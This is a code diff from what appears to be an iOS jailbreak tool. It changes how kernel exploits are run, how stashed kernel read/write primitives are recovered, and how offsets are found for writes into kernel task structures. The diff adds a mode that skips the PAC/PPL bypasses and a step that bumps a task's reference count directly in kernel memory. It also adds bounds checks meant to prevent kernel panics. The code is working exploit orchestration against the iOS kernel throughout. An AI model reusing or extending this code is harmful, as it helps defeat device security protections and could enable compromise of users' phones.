@@ -191,6 +191,7 @@ static NSString *DOKRWCurrentBootSessionUUID(void)
 - (NSError *)buildPhysRWPrimitive;
 - (NSError *)cleanUpExploits;
 - (NSError *)obtainKernelRWInProcess;
+@property (nonatomic, assign) BOOL krwOnlyMode;
 @end
 
 #pragma mark - Persistent kernel helper
@@ -234,6 +235,7 @@ static uint64_t gDOKRWHelperSlide = 0;
 static BOOL gDOKRWHelperKcall = NO;
 static uint32_t gDOKRWHelperExtmod = 0;
 static uint32_t gDOKRWExtmodOffset = 0;
+static uint32_t gDOKRWExtmodTaskLimit = 0;
 static pthread_mutex_t gDOKRWHelperLock = PTHREAD_MUTEX_INITIALIZER;
 
 static NSString *DOKRWHelperSocketPath(void)
@@ -293,6 +295,7 @@ static int DOKRWHelperSend(DOKRWHelperRequest *request, DOKRWHelperResponse *res
 static int DOKRWChildZeroExtmod(pid_t pid)
 {
     if (!gDOKRWExtmodOffset) return -1;
+    if (gDOKRWExtmodTaskLimit && gDOKRWExtmodOffset + 48 > gDOKRWExtmodTaskLimit) return -1;
     uint64_t proc = proc_find(pid);
     if (!proc) return -1;
     uint64_t task = proc_task(proc);
@@ -363,6 +366,7 @@ static int DOKRWHelperFork(void)
     }
     [jb resolveExtmodOffset];
     gDOKRWExtmodOffset = jb.extmodOffset;
+    gDOKRWExtmodTaskLimit = jb.extmodTaskLimit;
     if (!gDOKRWExtmodOffset) DOKRWLog(@"helper: extmod offset unresolved");
 
     NSString *sock = DOKRWHelperSocketPath();
@@ -734,6 +738,53 @@ int DOKRWHelperMain(const char *socketPath)
 
 #pragma mark - Pipeline
 
+- (BOOL)isKRWOnlyMode
+{
+    return _krwOnlyMode;
+}
+
+- (NSError *)recoverKernelRW
+{
+    if (_kernelRWReady) {
+        DOKRWLog(@"recoverKernelRW: already ready");
+        return nil;
+    }
+    // Recovery on a fresh launch needs gSystemInfo populated (koffsetof)
+    // before proc_self/RemoteCall can walk kernel structures.
+    NSError *gatherError = [self gatherSystemInformation];
+    if (gatherError) {
+        DOKRWLog(@"recoverKernelRW: patchfinding failed: %@", gatherError.localizedDescription);
+        return gatherError;
+    }
+    lara_offsets_init();
+    gPrimitives.kreadbuf = clearsword_kreadbuf;
+    gPrimitives.kwritebuf = clearsword_kwritebuf;
+    gPrimitives.krwMinSafeReadSize = 0x20;
+    if (!recover_krw_primitives()) {
+        DOKRWLog(@"recoverKernelRW: launchd stash not available");
+        return [NSError errorWithDomain:JBErrorDomain
+                                   code:JBErrorCodeFailedExploitation
+                               userInfo:@{NSLocalizedDescriptionKey : @"Kernel R/W stash is not available in this process."}];
+    }
+    g_ctx.control_socket = control_socket;
+    g_ctx.rw_socket = rw_socket;
+    g_ctx.kernel_base = kernel_base;
+    g_ctx.kernel_slide = kernel_slide;
+    gSystemInfo.kernelConstant.base = kernel_base;
+    gSystemInfo.kernelConstant.slide = kernel_slide;
+    // Translation only. physrw must NOT be rebuilt here: its PTE handoff sets
+    // up an ASID mapping for the old process, and a rebuilt one faulted in the
+    // kernel static region on the next launch. Without physrw the primitives
+    // fall back to phystokv + the socket kread/kwrite, which is the kernel
+    // direct map and needs nothing from the dead process.
+    jbinfo_initialize_boot_constants();
+    libjailbreak_translation_init();
+    libjailbreak_IOSurface_primitives_init();
+    _kernelRWReady = YES;
+    DOKRWLog(@"recoverKernelRW: recovered from launchd (translation only, direct-map physrw)");
+    return nil;
+}
+
 - (NSError *)obtainKernelRW
 {
     if ([self isJailbroken]) {
@@ -741,57 +792,44 @@ int DOKRWHelperMain(const char *socketPath)
         DOKRWLog(@"obtainKernelRW: roothide jailbreak present");
         return nil;
     }
-    if (!_kernelRWReady) {
-        // Recovery on a fresh launch needs gSystemInfo populated (koffsetof)
-        // before proc_self/RemoteCall can walk kernel structures.
-        NSError *gatherError = [self gatherSystemInformation];
-        if (gatherError) {
-            DOKRWLog(@"obtainKernelRW: recovery patchfinding failed: %@", gatherError.localizedDescription);
-            return gatherError;
-        }
-        lara_offsets_init();
-        gPrimitives.kreadbuf = clearsword_kreadbuf;
-        gPrimitives.kwritebuf = clearsword_kwritebuf;
-        gPrimitives.krwMinSafeReadSize = 0x20;
-        if (recover_krw_primitives()) {
-            g_ctx.control_socket = control_socket;
-            g_ctx.rw_socket = rw_socket;
-            g_ctx.kernel_base = kernel_base;
-            g_ctx.kernel_slide = kernel_slide;
-            gSystemInfo.kernelConstant.base = kernel_base;
-            gSystemInfo.kernelConstant.slide = kernel_slide;
-            // The exploit path builds this after exploitation; recovery used to skip
-            // it, so every physrw consumer ran on uninitialised state after a relaunch.
-            NSError *physError = [self buildPhysRWPrimitive];
-            if (physError) {
-                DOKRWLog(@"obtainKernelRW: physrw after recovery failed: %@", physError.localizedDescription);
-            }
-            _kernelRWReady = YES;
-            DOKRWLog(@"obtainKernelRW: recovered from stash (%@)", persist_status_summary());
-            return nil;
-        }
-    }
+    NSError *recoverError = [self recoverKernelRW];
+    if (!recoverError) return nil;
+    DOKRWLog(@"obtainKernelRW: recovery unavailable (%@), continuing to exploit", recoverError.localizedDescription);
     if (_kernelRWReady) {
         DOKRWLog(@"obtainKernelRW: already ready");
         return nil;
     }
     if ([self exploitRanThisBoot]) {
-        // Re-running ClearSword/Titan in the same boot corrupts kernel state and
-        // panics (GFX NMI in backboardd). Once the exploit has run, the only way
-        // back is recovery of the stashed sockets.
-        DOKRWLog(@"obtainKernelRW: recovery failed (%@) and the exploit already ran this boot; refusing to re-run it",
-                 persist_status_summary());
-        return [NSError errorWithDomain:JBErrorDomain
-                                   code:JBErrorCodeFailedExploitation
-                               userInfo:@{NSLocalizedDescriptionKey : @"Kernel R/W was obtained earlier in this boot but was not saved, so it cannot be restored. Restart the device and run again."}];
+        // Device-verified (iPhone13,2 / iOS 16.6, DarkSword): re-running the
+        // exploit in the same boot panics (GFX NMI). Auto re-run is opt-in only
+        // via the FFKRWRerunOnRestoreFailure preference; the default is a
+        // clean failure asking for a reboot.
+        if (![[NSUserDefaults standardUserDefaults] boolForKey:@"FFKRWRerunOnRestoreFailure"]) {
+            DOKRWLog(@"obtainKernelRW: recovery failed and the exploit already ran this boot; same-boot re-run panics (GFX NMI) - reboot required");
+            return [NSError errorWithDomain:JBErrorDomain
+                                       code:JBErrorCodeFailedExploitation
+                                   userInfo:@{NSLocalizedDescriptionKey : @"Kernel R/W from this boot could not be recovered (stashed state decayed). Reboot the device and run it again."}];
+        }
+        static BOOL rerunAttempted = NO;
+        if (rerunAttempted) {
+            DOKRWLog(@"obtainKernelRW: recovery failed and re-run was already attempted this launch; reboot required");
+            return [NSError errorWithDomain:JBErrorDomain
+                                       code:JBErrorCodeFailedExploitation
+                                   userInfo:@{NSLocalizedDescriptionKey : @"Kernel R/W from this boot could not be recovered. Reboot the device and run it again."}];
+        }
+        rerunAttempted = YES;
+        DOKRWLog(@"obtainKernelRW: recovery failed and the exploit already ran this boot; re-running it to rebuild KRW (opt-in, known panic risk)");
     }
     NSError *error = [self obtainKernelRWInProcess];
     if (error) return error;
     _kernelRWReady = YES;
-    control_socket = g_ctx.control_socket;
-    rw_socket = g_ctx.rw_socket;
-    kernel_base = g_ctx.kernel_base;
-    kernel_slide = g_ctx.kernel_slide;
+    if (g_ctx.control_socket > 0 && g_ctx.rw_socket > 0) {
+        // ClearSword-style socket exploit produced the sockets; sync them into
+        // the stash globals. For DarkSword the exploit already called
+        // krw_persist_set_krw itself and g_ctx is untouched, so don't clobber
+        // it with garbage here.
+        krw_persist_set_krw(g_ctx.control_socket, g_ctx.rw_socket, g_ctx.kernel_base, g_ctx.kernel_slide);
+    }
     lara_offsets_init();
     if (transfer_krw_to_launchd()) {
         DOKRWLog(@"obtainKernelRW: stashed (%@)", persist_status_summary());
@@ -847,13 +885,21 @@ int DOKRWHelperMain(const char *socketPath)
         }
         DOKRWLog(@"obtainKernelRW: exploitation done (kcall=%@)", [self isKcallAvailable] ? @"yes" : @"no");
 
-        error = [self buildPhysRWPrimitive];
-        if (error) {
-            DOKRWLog(@"obtainKernelRW: physrw failed: %@", error.localizedDescription);
-            [self cleanUpExploits];
-            return error;
+        if (_krwOnlyMode) {
+            // physrw is only needed for the jailbreak's kcall/PTE stack. In
+            // external KRW mode physreadbuf falls back to phystokv + kreadbuf,
+            // which avoids the fragile page-table handoff entirely.
+            DOKRWLog(@"obtainKernelRW: physrw skipped (direct-map phystokv fallback)");
         }
-        DOKRWLog(@"obtainKernelRW: physrw done");
+        else {
+            error = [self buildPhysRWPrimitive];
+            if (error) {
+                DOKRWLog(@"obtainKernelRW: physrw failed: %@", error.localizedDescription);
+                [self cleanUpExploits];
+                return error;
+            }
+            DOKRWLog(@"obtainKernelRW: physrw done");
+        }
 
         NSError *cleanupError = [self cleanUpExploits];
         if (cleanupError) {
@@ -995,17 +1041,18 @@ int DOKRWHelperMain(const char *socketPath)
     if (!kernelExploits.count) {
         return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:@"Kernel exploit is required but we did not find any"}];
     }
-    if (!pacBypass && [DOEnvironmentManager sharedManager].isPACBypassRequired) {
-        return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:@"PAC bypass is required but we did not find any"}];
-    }
-    if (!pplBypass && [DOEnvironmentManager sharedManager].isPPLBypassRequired) {
-        if ([DOEnvironmentManager sharedManager].isSPTM) {
-            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:@"SPTM bypass is required but we did not find any"}];
-        }
-        else {
-            return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:@"PPL bypass is required but we did not find any"}];
-        }
-    }
+
+
+    // The socket-based kernel exploits only write kernel DATA. PAC/PPL bypasses
+    // exist to patch kernel code (AMFI, launchd hooks, ...), which the external
+    // KRW/attach stack never does. FFKRW is an external kernel R/W provider:
+    // it only reads/writes kernel data and never patches kernel code, so the
+    // bypasses are skipped entirely (_krwOnlyMode). This lifts the A14+ cap
+    // from 17.3.1 to 26.0.1 (lara/darksword-kexploit-fun work the same way)
+    // and avoids the fragile second stage (Titan re-entry panics with GFX NMI
+    // on 16.6).
+    _krwOnlyMode = YES;
+    DOKRWLog(@"exploit: external KRW mode, skipping PAC/PPL bypasses");
 
     DOExploit *kernelExploit = nil;
     for (DOExploit *candidate in kernelExploits) {
@@ -1016,11 +1063,15 @@ int DOKRWHelperMain(const char *socketPath)
             DOKRWLog(@"exploit: kernel=%@ failed to load: %s", candidate.displayName, dlerror() ?: "");
             continue;
         }
+        DOKRWLog(@"exploit: kernel run begin (%@)", candidate.name);
         if ([candidate run] != 0) {
             DOKRWLog(@"exploit: kernel=%@ failed to run, trying the next one", candidate.displayName);
             [candidate cleanup];
             continue;
         }
+        DOKRWLog(@"exploit: kernel run done base=0x%llx slide=0x%llx",
+                 (unsigned long long)gSystemInfo.kernelConstant.base,
+                 (unsigned long long)gSystemInfo.kernelConstant.slide);
         kernelExploit = candidate;
         break;
     }
@@ -1032,20 +1083,22 @@ int DOKRWHelperMain(const char *socketPath)
     [exploitDefaults setObject:(kernelExploit.displayName ?: @"") forKey:@"DOKRWLastKernelExploitName"];
     [exploitDefaults setObject:@(kernelExploit.persistentTransport) forKey:@"DOKRWLastKernelExploitResumable"];
 
-    DOKRWLog(@"exploit: kernel=%@ pac=%@ ppl=%@", kernelExploit.displayName, pacBypass.displayName ?: @"none", pplBypass.displayName ?: @"none");
+    DOKRWLog(@"exploit: kernel=%@ pac=%@ ppl=%@ krwOnly=%d", kernelExploit.displayName, pacBypass.displayName ?: @"none", pplBypass.displayName ?: @"none", _krwOnlyMode);
 
+    DOKRWLog(@"exploit: translation init begin");
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
     libjailbreak_IOSurface_primitives_init();
+    DOKRWLog(@"exploit: translation init done");
 
-    if (pacBypass) {
+    if (pacBypass && !_krwOnlyMode) {
         [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:DOLocalizedString(@"Bypassing PAC (%@)"), pacBypass.name] debug:NO];
         if ([pacBypass load] != 0) {[kernelExploit cleanup]; return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedLoadingExploit userInfo:@{NSLocalizedDescriptionKey:[NSString stringWithFormat:@"Failed to load PAC bypass: %s", dlerror()]}];};
         if ([pacBypass run] != 0) {[kernelExploit cleanup]; return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedExploitation userInfo:@{NSLocalizedDescriptionKey:@"Failed to bypass PAC"}];}
         gSystemInfo.jailbreakInfo.usesPACBypass = true;
     }
 
-    if ([[DOEnvironmentManager sharedManager] isPPLBypassRequired]) {
+    if (pplBypass && !_krwOnlyMode && [[DOEnvironmentManager sharedManager] isPPLBypassRequired]) {
         if ([DOEnvironmentManager sharedManager].isSPTM) {
             [[DOUIManager sharedInstance] sendLog:[NSString stringWithFormat:DOLocalizedString(@"Bypassing SPTM (%@)"), pplBypass.name] debug:NO];
         }
@@ -1068,13 +1121,14 @@ int DOKRWHelperMain(const char *socketPath)
 {
     int r = -1;
     BOOL usePTE = device_supports_physrw_pte();
-    DOKRWLog(@"physrw: using %@", usePTE ? @"pte" : @"physmap");
+    DOKRWLog(@"physrw: using %@ begin", usePTE ? @"pte" : @"physmap");
     if (usePTE) {
         r = libjailbreak_physrw_pte_init(false, 0);
     }
     else {
         r = libjailbreak_physrw_init(false);
     }
+    DOKRWLog(@"physrw: init returned %d", r);
     if (r != 0) {
         return [NSError errorWithDomain:JBErrorDomain code:JBErrorCodeFailedBuildingPhysRW userInfo:@{NSLocalizedDescriptionKey:[NSString stringWithFormat:@"Failed to build phys r/w primitive: %d", r]}];
     }
@@ -1213,19 +1267,20 @@ int DOKRWHelperMain(const char *socketPath)
 
 #pragma mark - Task / extmod helpers
 
-// proc_task() on iOS 16+ is proc + sizeof(proc), so a struct size that is even one
-// pointer short makes every task-relative write land inside the proc object. On
-// 20G75 the panic was a 32-byte write at proc+0xD50 in the proc_task zone, whose
-// objects are 0xD58 long: exactly that failure shape. The task's vm_map is a kernel
-// pointer, so it is a cheap way to tell a real task from a shifted one.
+// proc_task() is proc + sizeof(proc) on iOS 16+, or a pointer read from the proc
+// when koffsetof(proc, task) is non-zero. Either way a struct size or offset that
+// is even one pointer short makes every task-relative write land inside the proc
+// object: on 20G75 a 32-byte chunk hit proc+0xD50 in the proc_task zone, whose
+// objects are 0xD58 long. A real task has a kernel vm_map pointer, so check
+// before writing.
 - (BOOL)validateTaskPointer:(uint64_t)task forProc:(uint64_t)proc
 {
     if (!task || !proc || task <= proc) return NO;
     uint32_t mapOffset = koffsetof(task, map);
     if (mapOffset == 0) return YES; // nothing to check against on this build
-    uint64_t map = kread64(task + mapOffset);
+    uint64_t map = kread_ptr(task + mapOffset);
     if (map < 0xffff000000000000ULL || (map & 0x7) != 0) {
-        DOKRWLog(@"task: proc_task(proc=0x%llx) = 0x%llx looks shifted (map=0x%llx, sizeof(proc)=0x%x)",
+        DOKRWLog(@"task: proc_task(proc=0x%llx) = 0x%llx rejected (map=0x%llx sizeof(proc)=0x%x)",
                  proc, task, map, ksizeof(proc));
         return NO;
     }
@@ -1241,7 +1296,29 @@ int DOKRWHelperMain(const char *socketPath)
         proc_rele(proc);
         return 0;
     }
-    proc_rele(proc);
+    DOKRWLog(@"extmod: pid=%d proc=0x%llx task=0x%llx delta=0x%llx sizeof(proc)=0x%x",
+             pid, proc, task, task - proc, ksizeof(proc));
+
+    // task starts with lck_mtx_t (16 bytes) then os_refcnt_t ref_count.
+    // Pin it before proc_rele: dropping the last proc reference can free the
+    // task and its vm_map, and the extmod write that follows would be a UAF.
+    uint32_t ref = kread32(task + 0x10);
+    uint8_t active = 0;
+    kreadbuf(task + 0x14, &active, 1);
+    if (!ref || ref > 0x10000 || !active) {
+        DOKRWLog(@"extmod: task dead/suspicious task=0x%llx ref=%u active=%u",
+                 (unsigned long long)task, ref, active);
+        proc_rele(proc);
+        return 0;
+    }
+    if (kwrite32(task + 0x10, ref + 1) == 0) {
+        proc_rele(proc);
+        return task;
+    }
+    // Pin failed but the task looked alive: leak the proc reference instead
+    // of handing back a pointer that proc_rele could free.
+    DOKRWLog(@"extmod: task pin failed task=0x%llx ref=%u; leaking proc ref",
+             (unsigned long long)task, ref);
     return task;
 }
 
@@ -1249,6 +1326,10 @@ int DOKRWHelperMain(const char *socketPath)
 {
     if (!task || offset == 0) return NO;
     uint64_t zeros[6] = {0};
+    if (_extmodTaskLimit && offset + sizeof(zeros) > _extmodTaskLimit) {
+        DOKRWLog(@"extmod: refusing offset 0x%x (task limit 0x%x)", offset, _extmodTaskLimit);
+        return NO;
+    }
     return kwritebuf(task + offset, zeros, sizeof(zeros)) == 0;
 }
 
@@ -1264,9 +1345,9 @@ typedef struct {
     uint32_t offset;
 } DOKRWExtmodOffsetEntry;
 
-// Pinned offsets for known kernel builds. Runtime discovery results are cached
-// per build in /var/mobile/Documents/kernelrw_extmod_offsets.plist, so this
-// table only needs entries for builds you want to force without discovery.
+// Pinned offsets for known kernel builds. Runtime discovery runs first and
+// works on every build; this table is only a fallback when discovery cannot
+// perturb our own extmod counters.
 static const DOKRWExtmodOffsetEntry kDOKRWExtmodOffsets[] = {
     { "20G75", 0x438 },
     // { "22F76", 0x000 },
@@ -1287,6 +1368,11 @@ static NSString *DOKRWOSVersion(void)
 {
     if (gDOKRWHelperActive) return gDOKRWHelperExtmod;
     return _extmodOffset;
+}
+
+- (uint32_t)extmodTaskLimit
+{
+    return _extmodTaskLimit;
 }
 
 - (BOOL)readOwnExtmodStatistics:(int64_t *)stats
@@ -1370,16 +1456,29 @@ static BOOL DOKRWStatsAreZero(const int64_t *stats)
     if (!offset || !task) return NO;
     int64_t stats[6] = {0};
     if (![self readOwnExtmodStatistics:stats]) return NO;
+    // A zero block compares equal to any zeroed task field, so it proves
+    // nothing. Bump our own counters first; without a non-zero block the
+    // cached/discovered offset cannot be trusted.
+    if (DOKRWStatsAreZero(stats)) {
+        if (![self perturbOwnExtmodStatistics]) return NO;
+        if (![self readOwnExtmodStatistics:stats]) return NO;
+        if (DOKRWStatsAreZero(stats)) return NO;
+    }
     int64_t disk[6] = {0};
     if (kreadbuf(task + offset, disk, sizeof(disk)) != 0) return NO;
     return memcmp(stats, disk, sizeof(stats)) == 0;
 }
 
-- (BOOL)discoverExtmodOffset:(uint32_t *)outOffset task:(uint64_t)task
+- (BOOL)discoverExtmodOffset:(uint32_t *)outOffset task:(uint64_t)task limit:(uint32_t)limit
 {
     uint8_t *buffer = malloc(0x1000);
     if (!buffer) return NO;
 
+    // The extmod block lives before task_can_transfer_memory_ownership on every
+    // supported XNU. Never read or match past that field: a false positive near
+    // the end of the task used to produce offset 0x620 and an out-of-object
+    // ClearSword write.
+    size_t scanEnd = limit ? MIN((size_t)limit, (size_t)0x1000) : 0x1000;
     NSMutableSet<NSNumber *> *candidates = nil;
 
     for (int attempt = 0; attempt < 4; attempt++) {
@@ -1390,13 +1489,15 @@ static BOOL DOKRWStatsAreZero(const int64_t *stats)
         if (DOKRWStatsAreZero(stats)) continue;
 
         size_t got = 0;
-        for (size_t off = 0; off < 0x1000; off += 0x100) {
-            if (kreadbuf(task + off, buffer + off, 0x100) != 0) break;
-            got = off + 0x100;
+        for (size_t off = 0; off < scanEnd; off += 0x100) {
+            size_t chunk = MIN((size_t)0x100, scanEnd - off);
+            if (kreadbuf(task + off, buffer + off, chunk) != 0) break;
+            got = off + chunk;
         }
 
         NSMutableSet<NSNumber *> *matches = [NSMutableSet new];
         for (size_t off = 0; off + 48 <= got; off += 8) {
+            if (limit && off + 48 > limit) continue;
             if (memcmp(buffer + off, stats, 48) == 0) {
                 [matches addObject:@(off)];
             }
@@ -1422,7 +1523,7 @@ static BOOL DOKRWStatsAreZero(const int64_t *stats)
 
     if (candidates.count == 1) {
         uint32_t offset = (uint32_t)[candidates.anyObject unsignedIntegerValue];
-        if (offset != 0 && offset < 0x1000) {
+        if (offset != 0 && offset < 0x1000 && (!limit || offset + 48 <= limit)) {
             *outOffset = offset;
             return YES;
         }
@@ -1443,46 +1544,67 @@ static BOOL DOKRWStatsAreZero(const int64_t *stats)
         }
 
         NSString *osversion = DOKRWOSVersion();
-        uint64_t proc = proc_find(getpid());
-        if (!proc) return NO;
-        uint64_t task = proc_task(proc);
-        proc_rele(proc);
+        uint64_t task = [self kernelTaskForPid:getpid()];
         if (!task) return NO;
 
+        // extmod_statistics is before task_can_transfer_memory_ownership in
+        // every supported XNU, and XPF resolves that field for iOS 15+. This is
+        // a build-independent upper bound: a stale or mis-discovered offset can
+        // no longer make the 48-byte write leave the task object.
+        uint32_t taskLimit = koffsetof(task, task_can_transfer_memory_ownership);
+        if (taskLimit == 0) {
+            DOKRWLog(@"extmod: task field bound unavailable; skipping zeroing");
+            return NO;
+        }
+
         NSDictionary *cachedDict = [NSDictionary dictionaryWithContentsOfFile:DO_EXTMOD_OFFSET_CACHE];
-        if (osversion && cachedDict[osversion]) {
-            uint32_t offset = [cachedDict[osversion] unsignedIntValue];
-            if ([self verifyExtmodOffset:offset task:task]) {
-                _extmodOffset = offset;
-                DOKRWLog(@"extmod: using cached offset 0x%x for %@", offset, osversion);
-                return YES;
-            }
-            DOKRWLog(@"extmod: cached offset 0x%x for %@ failed verification", offset, osversion);
-        }
 
-        for (int i = 0; kDOKRWExtmodOffsets[i].osversion; i++) {
-            NSString *pinnedVersion = [NSString stringWithUTF8String:kDOKRWExtmodOffsets[i].osversion];
-            if (osversion && [osversion isEqualToString:pinnedVersion]) {
-                uint32_t offset = kDOKRWExtmodOffsets[i].offset;
-                if ([self verifyExtmodOffset:offset task:task]) {
-                    _extmodOffset = offset;
-                    DOKRWLog(@"extmod: using pinned offset 0x%x for %@", offset, osversion);
-                    return YES;
-                }
-                DOKRWLog(@"extmod: pinned offset 0x%x for %@ failed verification", offset, osversion);
-            }
-        }
-
+        // Discovery verifies the offset against the live task and works on any
+        // build, so it runs before the per-build pin.
         uint32_t discovered = 0;
-        if ([self discoverExtmodOffset:&discovered task:task]) {
+        if ([self discoverExtmodOffset:&discovered task:task limit:taskLimit]) {
             _extmodOffset = discovered;
+            _extmodTaskLimit = taskLimit;
             if (osversion) {
                 NSMutableDictionary *cache = cachedDict ? [cachedDict mutableCopy] : [NSMutableDictionary new];
                 cache[osversion] = @(discovered);
                 [cache writeToFile:DO_EXTMOD_OFFSET_CACHE atomically:YES];
             }
-            DOKRWLog(@"extmod: resolved offset 0x%x for %@", discovered, osversion ?: @"?");
+            DOKRWLog(@"extmod: resolved offset 0x%x for %@ (task limit 0x%x)",
+                     discovered, osversion ?: @"?", taskLimit);
             return YES;
+        }
+
+        // Discovery needs task_for_pid on another process. If that is denied,
+        // fall back to a pin for the exact build, still bounded by taskLimit.
+        for (int i = 0; kDOKRWExtmodOffsets[i].osversion; i++) {
+            NSString *pinnedVersion = [NSString stringWithUTF8String:kDOKRWExtmodOffsets[i].osversion];
+            if (!osversion || ![osversion isEqualToString:pinnedVersion]) continue;
+
+            uint32_t offset = kDOKRWExtmodOffsets[i].offset;
+            if (offset && offset + 48 <= taskLimit) {
+                _extmodOffset = offset;
+                _extmodTaskLimit = taskLimit;
+                DOKRWLog(@"extmod: using pinned offset 0x%x for %@ (task limit 0x%x)",
+                         offset, osversion, taskLimit);
+                return YES;
+            }
+            DOKRWLog(@"extmod: pinned offset 0x%x for %@ rejected (task limit 0x%x)",
+                     offset, osversion, taskLimit);
+        }
+
+        // Last resort: a previously discovered offset for this exact build.
+        if (osversion && cachedDict[osversion]) {
+            uint32_t offset = [cachedDict[osversion] unsignedIntValue];
+            if (offset && offset + 48 <= taskLimit && [self verifyExtmodOffset:offset task:task]) {
+                _extmodOffset = offset;
+                _extmodTaskLimit = taskLimit;
+                DOKRWLog(@"extmod: using cached offset 0x%x for %@ (task limit 0x%x)",
+                         offset, osversion, taskLimit);
+                return YES;
+            }
+            DOKRWLog(@"extmod: cached offset 0x%x for %@ rejected (task limit 0x%x)",
+                     offset, osversion, taskLimit);
         }
 
         DOKRWLog(@"extmod: failed to resolve offset for %@", osversion ?: @"?");
